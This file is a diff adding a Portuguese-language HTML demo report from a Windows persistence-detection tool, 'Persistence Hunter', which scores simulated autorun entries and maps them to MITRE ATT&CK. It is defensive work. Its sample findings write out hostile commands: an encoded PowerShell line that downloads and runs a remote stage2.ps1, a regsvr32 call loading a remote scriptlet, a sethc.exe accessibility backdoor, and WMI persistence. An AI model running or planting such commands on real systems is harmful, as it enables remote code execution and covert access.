@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="pt-BR"><head><meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Persistence Hunter — vm</title>
+<style>
+:root{--bg:#0d1117;--panel:#161b22;--line:#30363d;--txt:#e6edf3;--mut:#8b949e;
+--critica:#d2a8ff;--alta:#ff7b72;--media:#e3b341;--baixa:#79c0ff;--info:#6e7681}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--txt);font:14px/1.5 Segoe UI,system-ui,sans-serif}
+header{padding:24px 32px;border-bottom:1px solid var(--line)}h1{margin:0;font-size:22px}
+h1 span{color:var(--alta)}.muted{color:var(--mut);font-size:12px}main{padding:24px 32px}
+.cards{display:flex;gap:12px;flex-wrap:wrap;margin-bottom:16px}
+.card{background:var(--panel);border:1px solid var(--line);border-left:4px solid;border-radius:8px;padding:10px 18px;
+color:var(--txt);cursor:pointer;min-width:110px;text-align:left;font:inherit}.card b{display:block;font-size:24px}
+.card.active{outline:2px solid var(--txt)}
+.card.info{border-left-color:var(--info)}.pill.info{background:var(--info)}.card.baixa{border-left-color:var(--baixa)}.pill.baixa{background:var(--baixa)}.card.media{border-left-color:var(--media)}.pill.media{background:var(--media)}.card.alta{border-left-color:var(--alta)}.pill.alta{background:var(--alta)}.card.critica{border-left-color:var(--critica)}.pill.critica{background:var(--critica)}
+input{width:100%;max-width:420px;padding:8px 12px;background:var(--panel);border:1px solid var(--line);
+border-radius:6px;color:var(--txt);margin-bottom:16px}
+table{width:100%;border-collapse:collapse;background:var(--panel);border-radius:8px;overflow:hidden}
+th,td{padding:10px;border-bottom:1px solid var(--line);text-align:left;vertical-align:top}
+th{color:var(--mut);font-weight:600;font-size:12px;text-transform:uppercase}
+.pill{color:#0d1117;font-weight:700;font-size:11px;padding:2px 8px;border-radius:10px}
+.score{font-weight:700;font-size:16px}code{font-family:Consolas,monospace;font-size:12px;word-break:break-all}
+.full{display:block;background:#0d1117;padding:8px;border-radius:6px;margin:8px 0}
+summary{cursor:pointer}ul{margin:6px 0;padding-left:18px}.mitre a{color:var(--baixa);display:block}
+.new{background:var(--alta);color:#0d1117;font-size:10px;font-weight:700;padding:1px 6px;border-radius:4px}
+.demo{background:var(--media);color:#0d1117;padding:6px 32px;font-weight:700}
+section{margin-top:24px}
+</style></head><body>
+<div class="demo">MODO DEMO — dados simulados</div>
+<header><h1>Persistence <span>Hunter</span></h1>
+<div class="muted">Host: vm · Gerado em 08/12/2026 22:47 · 15 entradas</div></header>
+<main>
+<div class="cards"><button class="card critica" data-sev="critica"><b>3</b><span>CRÍTICA</span></button><button class="card alta" data-sev="alta"><b>4</b><span>ALTA</span></button><button class="card media" data-sev="media"><b>0</b><span>MÉDIA</span></button><button class="card baixa" data-sev="baixa"><b>2</b><span>BAIXA</span></button><button class="card info" data-sev="info"><b>6</b><span>INFO</span></button></div>
+<input id="q" type="search" placeholder="Filtrar por nome, comando ou caminho…">
+<table><thead><tr><th>Severidade</th><th>Nota</th><th>Tipo</th><th>Entrada</th><th>Comando e motivos</th><th>MITRE</th></tr></thead>
+<tbody>
+<tr class="row" data-sev="critica" data-q="windowsupdater powershell.exe -nop -w hidden -executionpolicy bypass -enc sqbfafgaiaaoae4azqb3ac0atwbiagoazqbjahqaiaboaguadaauafcazqbiaemababpaguabgb0ackalgbeag8adwbuagwabwbhagqauwb0ahiaaqbuagcakaanaggadab0ahaaogavac8amgawadmalgawac4amqaxadmalga1adaalwbzahqayqbnaguamgauahaacwaxaccakqa= hkcu\software\microsoft\windows\currentversion\run">
+  <td><span class="pill critica">CRÍTICA</span></td>
+  <td class="score">100</td>
+  <td>Run Key</td>
+  <td><b>WindowsUpdater</b> <div class="muted">HKCU\Software\Microsoft\Windows\CurrentVersion\Run</div></td>
+  <td><details><summary><code>powershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGo…</code></summary>
+    <code class="full">powershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=</code><ul><li>[+15] Usa LOLBin &#x27;powershell.exe&#x27; para iniciar</li><li>[+30] Comando PowerShell ofuscado em Base64. Decodificado: IEX (New-Object Net.WebClient).DownloadString(&#x27;http://203.0.113.50/stage2.ps1&#x27;)</li><li>[+15] Janela oculta (-WindowStyle Hidden)</li><li>[+10] Ignora a política de execução (-ExecutionPolicy Bypass)</li><li>[+25] Padrão de download/execução remota: &#x27;IEX&#x27;</li><li>[+10] URL na linha de comando: http://203.0.113.50/stage2.ps1</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/001/" target="_blank" rel="noopener noreferrer">T1547.001</a> <a href="https://attack.mitre.org/techniques/T1059/001/" target="_blank" rel="noopener noreferrer">T1059.001</a> <a href="https://attack.mitre.org/techniques/T1027/" target="_blank" rel="noopener noreferrer">T1027</a> <a href="https://attack.mitre.org/techniques/T1564/003/" target="_blank" rel="noopener noreferrer">T1564.003</a> <a href="https://attack.mitre.org/techniques/T1105/" target="_blank" rel="noopener noreferrer">T1105</a></td>
+</tr>
+<tr class="row" data-sev="critica" data-q="winsvchost c:\users\public\libraries\svchost.exe hklm\system\currentcontrolset\services">
+  <td><span class="pill critica">CRÍTICA</span></td>
+  <td class="score">95</td>
+  <td>Serviço</td>
+  <td><b>WinSvcHost</b> <div class="muted">HKLM\SYSTEM\CurrentControlSet\Services</div></td>
+  <td><details><summary><code>C:\Users\Public\Libraries\svchost.exe</code></summary>
+    <code class="full">C:\Users\Public\Libraries\svchost.exe</code><ul><li>[+30] Executa a partir de local gravável pelo usuário (C:\Users\Public): C:\Users\Public\Libraries\svchost.exe</li><li>[+45] &#x27;svchost.exe&#x27; fora da pasta do sistema (c:\users\public\libraries) — possível disfarce</li><li>[+20] Executável sem assinatura digital</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1543/003/" target="_blank" rel="noopener noreferrer">T1543.003</a> <a href="https://attack.mitre.org/techniques/T1036/005/" target="_blank" rel="noopener noreferrer">T1036.005</a></td>
+</tr>
+<tr class="row" data-sev="critica" data-q="sethc.exe c:\windows\system32\cmd.exe hklm\software\microsoft\windows nt\currentversion\image file execution options\sethc.exe">
+  <td><span class="pill critica">CRÍTICA</span></td>
+  <td class="score">80</td>
+  <td>IFEO</td>
+  <td><b>sethc.exe</b> <div class="muted">HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe</div></td>
+  <td><details><summary><code>C:\Windows\System32\cmd.exe</code></summary>
+    <code class="full">C:\Windows\System32\cmd.exe</code><ul><li>[+5] Usa LOLBin &#x27;cmd.exe&#x27; para iniciar</li><li>[+35] Debugger IFEO sequestra a execução de &#x27;sethc.exe&#x27;</li><li>[+40] Backdoor de acessibilidade (abre shell na tela de login)</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1546/012/" target="_blank" rel="noopener noreferrer">T1546.012</a> <a href="https://attack.mitre.org/techniques/T1059/003/" target="_blank" rel="noopener noreferrer">T1059.003</a> <a href="https://attack.mitre.org/techniques/T1546/008/" target="_blank" rel="noopener noreferrer">T1546.008</a></td>
+</tr>
+<tr class="row" data-sev="alta" data-q="systemhealthcheck mshta.exe &quot;c:\users\joao\appdata\local\temp\xk7qzpw.hta&quot; \microsoft\windows\maintenance\">
+  <td><span class="pill alta">ALTA</span></td>
+  <td class="score">75</td>
+  <td>Tarefa</td>
+  <td><b>SystemHealthCheck</b> <div class="muted">\Microsoft\Windows\Maintenance\</div></td>
+  <td><details><summary><code>mshta.exe &quot;C:\Users\joao\AppData\Local\Temp\xk7qzpw.hta&quot;</code></summary>
+    <code class="full">mshta.exe &quot;C:\Users\joao\AppData\Local\Temp\xk7qzpw.hta&quot;</code><ul><li>[+30] Executa a partir de local gravável pelo usuário (pasta temporária): C:\Users\joao\AppData\Local\Temp\xk7qzpw.hta</li><li>[+25] Usa LOLBin &#x27;mshta.exe&#x27; para iniciar</li><li>[+10] Persistência aponta para script (.hta)</li><li>[+10] Nome com aparência aleatória: xk7qzpw.hta</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1053/005/" target="_blank" rel="noopener noreferrer">T1053.005</a> <a href="https://attack.mitre.org/techniques/T1218/005/" target="_blank" rel="noopener noreferrer">T1218.005</a></td>
+</tr>
+<tr class="row" data-sev="alta" data-q="fatura_dezembro.pdf.lnk &quot;c:\users\joao\downloads\fatura_dezembro.pdf.exe&quot; c:\users\joao\appdata\roaming\microsoft\windows\start menu\programs\startup">
+  <td><span class="pill alta">ALTA</span></td>
+  <td class="score">65</td>
+  <td>Inicializar</td>
+  <td><b>Fatura_Dezembro.pdf.lnk</b> <div class="muted">C:\Users\joao\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup</div></td>
+  <td><details><summary><code>&quot;C:\Users\joao\Downloads\Fatura_Dezembro.pdf.exe&quot;</code></summary>
+    <code class="full">&quot;C:\Users\joao\Downloads\Fatura_Dezembro.pdf.exe&quot;</code><ul><li>[+25] Executa a partir de local gravável pelo usuário (Downloads): C:\Users\joao\Downloads\Fatura_Dezembro.pdf.exe</li><li>[+30] Extensão dupla enganosa: fatura_dezembro.pdf.exe</li><li>[+10] Arquivo referenciado não existe (órfão ou apagado após execução)</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/001/" target="_blank" rel="noopener noreferrer">T1547.001</a> <a href="https://attack.mitre.org/techniques/T1036/007/" target="_blank" rel="noopener noreferrer">T1036.007</a></td>
+</tr>
+<tr class="row" data-sev="alta" data-q="adobesync regsvr32.exe /s /n /u /i:http://203.0.113.77/file.sct scrobj.dll hklm\software\microsoft\windows\currentversion\run">
+  <td><span class="pill alta">ALTA</span></td>
+  <td class="score">60</td>
+  <td>Run Key</td>
+  <td><b>AdobeSync</b> <div class="muted">HKLM\Software\Microsoft\Windows\CurrentVersion\Run</div></td>
+  <td><details><summary><code>regsvr32.exe /s /n /u /i:http://203.0.113.77/file.sct scrobj.dll</code></summary>
+    <code class="full">regsvr32.exe /s /n /u /i:http://203.0.113.77/file.sct scrobj.dll</code><ul><li>[+20] Usa LOLBin &#x27;regsvr32.exe&#x27; para iniciar</li><li>[+30] Técnica Squiblydoo (regsvr32 carregando scriptlet remoto)</li><li>[+10] URL na linha de comando: http://203.0.113.77/file.sct</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/001/" target="_blank" rel="noopener noreferrer">T1547.001</a> <a href="https://attack.mitre.org/techniques/T1218/010/" target="_blank" rel="noopener noreferrer">T1218.010</a></td>
+</tr>
+<tr class="row" data-sev="alta" data-q="scm updater c:\windows\system32\cmd.exe /c c:\programdata\cache\upd.bat root\subscription\commandlineeventconsumer">
+  <td><span class="pill alta">ALTA</span></td>
+  <td class="score">55</td>
+  <td>WMI</td>
+  <td><b>SCM Updater</b> <div class="muted">root\subscription\CommandLineEventConsumer</div></td>
+  <td><details><summary><code>C:\Windows\System32\cmd.exe /c C:\ProgramData\cache\upd.bat</code></summary>
+    <code class="full">C:\Windows\System32\cmd.exe /c C:\ProgramData\cache\upd.bat</code><ul><li>[+10] Executa a partir de local gravável pelo usuário (ProgramData): C:\ProgramData\cache\upd.bat</li><li>[+5] Usa LOLBin &#x27;cmd.exe&#x27; para iniciar</li><li>[+10] Persistência aponta para script (.bat)</li><li>[+30] Assinatura WMI permanente com consumidor executável — raríssimo em uso legítimo</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1546/003/" target="_blank" rel="noopener noreferrer">T1546.003</a> <a href="https://attack.mitre.org/techniques/T1059/003/" target="_blank" rel="noopener noreferrer">T1059.003</a></td>
+</tr>
+<tr class="row" data-sev="baixa" data-q="vendoragent c:\program files\vendor tools\agent service.exe hklm\system\currentcontrolset\services">
+  <td><span class="pill baixa">BAIXA</span></td>
+  <td class="score">15</td>
+  <td>Serviço</td>
+  <td><b>VendorAgent</b> <div class="muted">HKLM\SYSTEM\CurrentControlSet\Services</div></td>
+  <td><details><summary><code>C:\Program Files\Vendor Tools\agent service.exe</code></summary>
+    <code class="full">C:\Program Files\Vendor Tools\agent service.exe</code><ul><li>[+15] Caminho de serviço sem aspas com espaços (escalonamento de privilégio)</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1543/003/" target="_blank" rel="noopener noreferrer">T1543.003</a> <a href="https://attack.mitre.org/techniques/T1574/009/" target="_blank" rel="noopener noreferrer">T1574.009</a></td>
+</tr>
+<tr class="row" data-sev="baixa" data-q="onedrive &quot;c:\users\joao\appdata\local\microsoft\onedrive\onedrive.exe&quot; /background hkcu\software\microsoft\windows\currentversion\run">
+  <td><span class="pill baixa">BAIXA</span></td>
+  <td class="score">8</td>
+  <td>Run Key</td>
+  <td><b>OneDrive</b> <div class="muted">HKCU\Software\Microsoft\Windows\CurrentVersion\Run</div></td>
+  <td><details><summary><code>&quot;C:\Users\joao\AppData\Local\Microsoft\OneDrive\OneDrive.exe&quot; /background</code></summary>
+    <code class="full">&quot;C:\Users\joao\AppData\Local\Microsoft\OneDrive\OneDrive.exe&quot; /background</code><ul><li>[+8] Executa a partir de local gravável pelo usuário (AppData do usuário, mas assinado por Microsoft Corporation): C:\Users\joao\AppData\Local\Microsoft\OneDrive\OneDrive.exe</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/001/" target="_blank" rel="noopener noreferrer">T1547.001</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="securityhealth %windir%\system32\securityhealthsystray.exe hklm\software\microsoft\windows\currentversion\run">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Run Key</td>
+  <td><b>SecurityHealth</b> <div class="muted">HKLM\Software\Microsoft\Windows\CurrentVersion\Run</div></td>
+  <td><details><summary><code>%windir%\system32\SecurityHealthSystray.exe</code></summary>
+    <code class="full">%windir%\system32\SecurityHealthSystray.exe</code><ul><li>Binário do sistema em local padrão</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/001/" target="_blank" rel="noopener noreferrer">T1547.001</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="googleupdatetaskmachinecore &quot;c:\program files (x86)\google\update\googleupdate.exe&quot; /c \">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Tarefa</td>
+  <td><b>GoogleUpdateTaskMachineCore</b> <div class="muted">\</div></td>
+  <td><details><summary><code>&quot;C:\Program Files (x86)\Google\Update\GoogleUpdate.exe&quot; /c</code></summary>
+    <code class="full">&quot;C:\Program Files (x86)\Google\Update\GoogleUpdate.exe&quot; /c</code><ul><li>Nenhum indicador</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1053/005/" target="_blank" rel="noopener noreferrer">T1053.005</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="dnscache c:\windows\system32\svchost.exe -k networkservice -p hklm\system\currentcontrolset\services">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Serviço</td>
+  <td><b>Dnscache</b> <div class="muted">HKLM\SYSTEM\CurrentControlSet\Services</div></td>
+  <td><details><summary><code>C:\Windows\system32\svchost.exe -k NetworkService -p</code></summary>
+    <code class="full">C:\Windows\system32\svchost.exe -k NetworkService -p</code><ul><li>Binário do sistema em local padrão</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1543/003/" target="_blank" rel="noopener noreferrer">T1543.003</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="spooler c:\windows\system32\spoolsv.exe hklm\system\currentcontrolset\services">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Serviço</td>
+  <td><b>Spooler</b> <div class="muted">HKLM\SYSTEM\CurrentControlSet\Services</div></td>
+  <td><details><summary><code>C:\Windows\System32\spoolsv.exe</code></summary>
+    <code class="full">C:\Windows\System32\spoolsv.exe</code><ul><li>Binário do sistema em local padrão</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1543/003/" target="_blank" rel="noopener noreferrer">T1543.003</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="shell explorer.exe hklm\software\microsoft\windows nt\currentversion\winlogon">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Winlogon</td>
+  <td><b>Shell</b> <div class="muted">HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon</div></td>
+  <td><details><summary><code>explorer.exe</code></summary>
+    <code class="full">explorer.exe</code><ul><li>Nenhum indicador</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/004/" target="_blank" rel="noopener noreferrer">T1547.004</a></td>
+</tr>
+<tr class="row" data-sev="info" data-q="userinit c:\windows\system32\userinit.exe, hklm\software\microsoft\windows nt\currentversion\winlogon">
+  <td><span class="pill info">INFO</span></td>
+  <td class="score">0</td>
+  <td>Winlogon</td>
+  <td><b>Userinit</b> <div class="muted">HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon</div></td>
+  <td><details><summary><code>C:\Windows\system32\userinit.exe,</code></summary>
+    <code class="full">C:\Windows\system32\userinit.exe,</code><ul><li>Binário do sistema em local padrão</li></ul></details></td>
+  <td class="mitre"><a href="https://attack.mitre.org/techniques/T1547/004/" target="_blank" rel="noopener noreferrer">T1547.004</a></td>
+</tr></tbody></table>
+
+</main>
+<script>
+let sev=null;const q=document.getElementById('q');
+function apply(){const t=q.value.toLowerCase();document.querySelectorAll('.row').forEach(r=>{
+r.style.display=((!sev||r.dataset.sev===sev)&&r.dataset.q.includes(t))?'':'none'})}
+document.querySelectorAll('.card').forEach(c=>c.onclick=()=>{sev=sev===c.dataset.sev?null:c.dataset.sev;
+document.querySelectorAll('.card').forEach(x=>x.classList.toggle('active',x.dataset.sev===sev));apply()});
+q.oninput=apply;
+</script></body></html>
